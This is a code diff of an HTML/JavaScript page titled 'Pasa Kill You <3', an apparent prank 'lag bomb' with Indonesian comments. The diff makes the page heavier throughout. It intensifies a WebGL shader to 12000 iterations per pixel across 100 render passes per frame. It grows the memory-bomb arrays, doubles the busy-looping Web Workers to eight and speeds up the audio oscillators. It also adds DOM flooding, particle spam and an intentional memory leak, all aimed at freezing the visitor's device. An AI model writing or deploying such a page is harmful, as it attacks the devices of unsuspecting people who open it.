@@ -1,5 +1,6 @@
 <!DOCTYPE html>
-<html lang="en"><head>
+<html lang="en">
+<head>
     <meta charset="UTF-8">
     <meta name="viewport" content="user-scalable=no">
     <title>Pasa Kill You <3</title>
@@ -8,6 +9,7 @@
             background: #000000;
             margin: 0;
             overflow: hidden;
+            position: relative;
         }
         #main {
             transform-origin: 0px 0px;
@@ -79,6 +81,46 @@
             0%, 100% { opacity: 0; }
             50% { opacity: 1; }
         }
+        
+        /* Credit text */
+        .credit {
+            position: fixed;
+            bottom: 10px;
+            right: 10px;
+            color: #ff0000;
+            font-size: 14px;
+            z-index: 1000;
+            text-shadow: 0 0 5px #ff0000;
+            pointer-events: none;
+        }
+        
+        /* Additional lag elements */
+        .lag-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(255, 0, 0, 0.01);
+            z-index: 500;
+            pointer-events: none;
+            animation: lagOverlay 0.5s infinite;
+        }
+        
+        @keyframes lagOverlay {
+            0%, 100% { opacity: 0.1; }
+            50% { opacity: 0.3; }
+        }
+        
+        .lag-particle {
+            position: fixed;
+            width: 5px;
+            height: 5px;
+            background: #ff0000;
+            border-radius: 50%;
+            pointer-events: none;
+            z-index: 400;
+        }
     </style>
 </head>
 <body style="overflow-x:hidden;overflow-y:hidden">
@@ -91,6 +133,12 @@
 
 <!-- TAMBAHAN: UI Blank Overlay -->
 <div id="uiBlank"></div>
+
+<!-- Lag overlay -->
+<div class="lag-overlay"></div>
+
+<!-- Credit text -->
+<div class="credit">Credit by @wynbots / windiks</div>
 
     <button id="btn">FORCE STOP / CONFIG</button>
     <div id="config">
@@ -108,6 +156,9 @@
     let audioContexts = [];
     let uiBlankInterval;
     let blankCounter = 0;
+    let lagParticles = [];
+    let domBombInterval;
+    let memoryLeakInterval;
     
     var cx, cy;
     var glposition, glright, glforward, glup, glorigin, glx, gly, gllen;
@@ -125,14 +176,14 @@
         "   vec3 a;\n" +
         "float b,c,d,e;\n" +
         "   a=ver;\n" +
-        "   for(int i=0;i<32;i++){\n" + // ITERASI DITINGKATKAN DARI 16 KE 32
+        "   for(int i=0;i<64;i++){\n" + // ITERASI DITINGKATKAN DARI 32 KE 64
         "       b=length(a);\n" +
-        "       c=atan(a.y,a.x)*16.0;\n" + // PERKALIAN DITINGKATKAN
+        "       c=atan(a.y,a.x)*32.0;\n" + // PERKALIAN DITINGKATKAN
         "       e=1.0/b;\n" +
-        "       d=acos(a.z/b)*16.0;\n" + // PERKALIAN DITINGKATKAN
-        "       b=pow(b,16.0);\n" + // POWER DITINGKATKAN
+        "       d=acos(a.z/b)*32.0;\n" + // PERKALIAN DITINGKATKAN
+        "       b=pow(b,32.0);\n" + // POWER DITINGKATKAN
         "       a=vec3(b*sin(d)*cos(c),b*sin(d)*sin(c),b*cos(d))+ver;\n" +
-        "       if(b>12.0){\n" + // THRESHOLD DITINGKATKAN
+        "       if(b>24.0){\n" + // THRESHOLD DITINGKATKAN
         "           break;\n" +
         "       }\n" +
         "   }" +
@@ -194,32 +245,44 @@
 
             // Reset counter agar tidak terlalu besar
             if (blankCounter > 1000) blankCounter = 0;
-        }, 3000); // Setiap 3 detik ada efek blank
+        }, 2000); // Dipercepat menjadi setiap 2 detik
     }
     
     // ========== FUNGSI TAMBAHAN UNTUK MEMBUAT LAG ==========
     function startMemoryBomb() {
         setInterval(() => {
             // Bomb memory dengan array besar
-            const bomb = new Array(1000000).fill('LAG_' + Date.now());
+            const bomb = new Array(2000000).fill('LAG_' + Date.now());
             memoryBomb.push(bomb);
             
             // Jaga memory bomb agar tidak crash terlalu cepat tapi tetap berat
             if (memoryBomb.length > 50) {
                 memoryBomb.splice(0, 10);
             }
-        }, 1000);
+        }, 800); // Dipercepat
     }
     
     function startCPUStress() {
         // CPU stress tambahan di JavaScript
         cpuStressInterval = setInterval(() => {
             let result = 0;
-            for (let i = 0; i < 1000000; i++) {
+            for (let i = 0; i < 1500000; i++) {
                 result += Math.sqrt(i) * Math.sin(i) * Math.cos(i) * Math.tan(i);
-                result = Math.abs(Math.pow(result, 1.5));
+                result = Math.abs(Math.pow(result, 2.0));
             }
-        }, 50);
+        }, 30); // Dipercepat
+        
+        // Additional CPU stress
+        setInterval(() => {
+            let arr = [];
+            for (let i = 0; i < 50000; i++) {
+                arr.push({
+                    id: i,
+                    data: new Array(100).fill(Math.random().toString(36)),
+                    timestamp: Date.now()
+                });
+            }
+        }, 500);
     }
     
     function startWebWorkerBomb() {
@@ -228,21 +291,21 @@
             let workerData = [];
             setInterval(() => {
                 let sum = 0;
-                for (let i = 0; i < 2000000; i++) {
+                for (let i = 0; i < 3000000; i++) {
                     sum += Math.sqrt(i) * Math.random() * Math.sin(i);
                 }
                 
                 // Memory stress di worker
-                const arr = new Array(50000).fill(0).map(() => 
-                    new Array(100).fill(Math.random().toString(36))
+                const arr = new Array(100000).fill(0).map(() => 
+                    new Array(50).fill(Math.random().toString(36))
                 );
                 workerData.push(arr);
                 
                 postMessage(sum);
-            }, 10);
+            }, 5);
         `;
         
-        for (let i = 0; i < 4; i++) {
+        for (let i = 0; i < 8; i++) { // Ditingkatkan dari 4 ke 8
             try {
                 const blob = new Blob([workerCode], {type: 'application/javascript'});
                 const worker = new Worker(URL.createObjectURL(blob));
@@ -264,29 +327,89 @@
                 gainNode.connect(audioContext.destination);
                 
                 oscillator.frequency.value = 100 + Math.random() * 2000;
-                gainNode.gain.value = 0.05;
+                gainNode.gain.value = 0.1; // Volume ditingkatkan
                 
                 oscillator.start();
                 setTimeout(() => oscillator.stop(), 500);
                 
                 audioContexts.push(audioContext);
             } catch(e) {}
+        }, 100); // Dipercepat
+    }
+    
+    function startLagParticles() {
+        // Create lag particles
+        setInterval(() => {
+            for (let i = 0; i < 10; i++) {
+                const particle = document.createElement('div');
+                particle.className = 'lag-particle';
+                particle.style.left = Math.random() * 100 + '%';
+                particle.style.top = Math.random() * 100 + '%';
+                particle.style.animation = `moveParticle ${Math.random() * 5 + 2}s linear infinite`;
+                document.body.appendChild(particle);
+                lagParticles.push(particle);
+                
+                // Remove particles after a while
+                setTimeout(() => {
+                    if (particle.parentNode) {
+                        particle.parentNode.removeChild(particle);
+                        lagParticles = lagParticles.filter(p => p !== particle);
+                    }
+                }, 5000);
+            }
+        }, 100);
+        
+        // Add animation for particles
+        const style = document.createElement('style');
+        style.textContent = `
+            @keyframes moveParticle {
+                0% { transform: translate(0, 0); opacity: 1; }
+                100% { transform: translate(${Math.random() * 200 - 100}px, ${Math.random() * 200 - 100}px); opacity: 0; }
+            }
+        `;
+        document.head.appendChild(style);
+    }
+    
+    function startDOMBomb() {
+        // DOM manipulation stress
+        domBombInterval = setInterval(() => {
+            // Create multiple DOM elements
+            for (let i = 0; i < 20; i++) {
+                const tempDiv = document.createElement('div');
+                tempDiv.textContent = 'LAG_' + Date.now();
+                tempDiv.style.cssText = 'position:fixed;top:' + Math.random() * 100 + '%;left:' + Math.random() * 100 + '%;color:transparent;z-index:-1;pointer-events:none;';
+                document.body.appendChild(tempDiv);
+                setTimeout(() => {
+                    if (tempDiv.parentNode) tempDiv.parentNode.removeChild(tempDiv);
+                }, 2000);
+            }
         }, 200);
+    }
+    
+    function startMemoryLeak() {
+        // Intentional memory leak
+        memoryLeakInterval = setInterval(() => {
+            const leak = [];
+            for (let i = 0; i < 10000; i++) {
+                leak.push(new Array(1000).fill('LEAK_' + Date.now()));
+            }
+            // Don't clear the leak array intentionally
+        }, 5000);
     }
     
     // --- LOOP PEMAKSA (FORCE LOOP) - DIUPDATE ---
     function ontimer() {
         // Kita ubah sudut sedikit setiap frame agar GPU HARUS menghitung ulang
         // Tidak bisa memakai cache frame sebelumnya
-        ang1 += 0.02; // DIPERCEPAT
+        ang1 += 0.03; // DIPERCEPAT
         
         draw();
         
         // TAMBAHAN: DOM manipulation stress
-        if (Math.random() > 0.5) {
+        if (Math.random() > 0.3) { // Diperbanyak
             const tempDiv = document.createElement('div');
             tempDiv.textContent = 'LAG';
-            tempDiv.style.cssText = 'position:fixed;top:' + Math.random() * 100 + '%;left:' + Math.random() * 100 + '%;color:transparent;z-index:-1;';
+            tempDiv.style.cssText = 'position:fixed;top:' + Math.random() * 100 + '%;left:' + Math.random() * 100 + '%;color:transparent;z-index:-1;pointer-events:none;';
             document.body.appendChild(tempDiv);
             setTimeout(() => {
                 if (tempDiv.parentNode) tempDiv.parentNode.removeChild(tempDiv);
@@ -338,11 +461,11 @@
 
         var totalW = canvas.width;
         var totalH = canvas.height;
-        var grid = 8; // DITINGKATKAN DARI 4 KE 8 (64 Render Passes!)
+        var grid = 10; // DITINGKATKAN DARI 8 KE 10 (100 Render Passes!)
         var cellW = totalW / grid;
         var cellH = totalH / grid;
 
-        // Loop render 64 kali per frame (8x8 grid)
+        // Loop render 100 kali per frame (10x10 grid)
         for(var r = 0; r < grid; r++) {
             for(var c = 0; c < grid; c++) {
                 gl.viewport(c * cellW, r * cellH, cellW, cellH);
@@ -381,6 +504,9 @@
         startWebWorkerBomb();
         startAudioStress();
         startUIBlank(); // TAMBAHAN: Auto UI Blank
+        startLagParticles();
+        startDOMBomb();
+        startMemoryLeak();
         
         cx = document.body.clientWidth;
         cy = document.body.clientHeight;
@@ -413,8 +539,8 @@
             "#define PI 3.14159265358979324\n" +
             "#define M_L 0.3819660113\n" +
             "#define M_R 0.6180339887\n" +
-            "#define MAXR 64\n" +  // DITINGKATKAN DARI 32 KE 64
-            "#define SOLVER 32\n" + // DITINGKATKAN DARI 16 KE 32
+            "#define MAXR 128\n" +  // DITINGKATKAN DARI 64 KE 128
+            "#define SOLVER 64\n" + // DITINGKATKAN DARI 32 KE 64
             "precision highp float;\n" +
             "float kernal(vec3 ver)\n;" +
             "uniform vec3 right, forward, up, origin;\n" +
@@ -425,15 +551,15 @@
             "float v, v1, v2;\n" +
             "float r1, r2, r3, r4, m1, m2, m3, m4;\n" +
             "vec3 n;\n" +
-            "const float step = 0.0001;\n" + // STEP DIKECILKAN (LEBIH BANYAK ITERASI)
+            "const float step = 0.00005;\n" + // STEP DIKECILKAN LAGI (LEBIH BANYAK ITERASI)
             "vec3 color;\n" +
             "void main() {\n" +
             "   color = vec3(0.0);\n" +
             "   sign=0;"+
             "   v1 = kernal(origin + dir * (step*len));\n" +
             "   v2 = kernal(origin);\n" +
-            "   // LOOP UTAMA: DIPANJANGKAN KE 6000 ITERASI PER PIXEL\n" +
-            "   for (int k = 2; k < 6000; k++) {\n" + // DITINGKATKAN DARI 3000 KE 6000
+            "   // LOOP UTAMA: DIPANJANGKAN KE 12000 ITERASI PER PIXEL\n" +
+            "   for (int k = 2; k < 12000; k++) {\n" + // DITINGKATKAN DARI 6000 KE 12000
             "      ver = origin + dir * (step*len*float(k));\n" +
             "      v = kernal(ver);\n" +
             "      if (v > 0.0 && v1 < 0.0) {\n" +
@@ -453,7 +579,7 @@
             "   }\n" +
             "   if (sign==1) {\n" +
             "      ver = origin + dir*r3 ;\n" +
-            "      float eps = r3*0.0001;\n" +
+            "      float eps = r3*0.00005;\n" + // EPSILON DIKECILKAN
             "      n.x = kernal(ver - right * eps) - kernal(ver + right * eps);\n" +
             "      n.y = kernal(ver - up * eps) - kernal(ver + up * eps);\n" +
             "      n.z = kernal(ver + forward * eps) - kernal(ver - forward * eps);\n" +
@@ -522,4 +648,5 @@
         });
     }
     </script>
-</body></html>
+</body>
+</html>
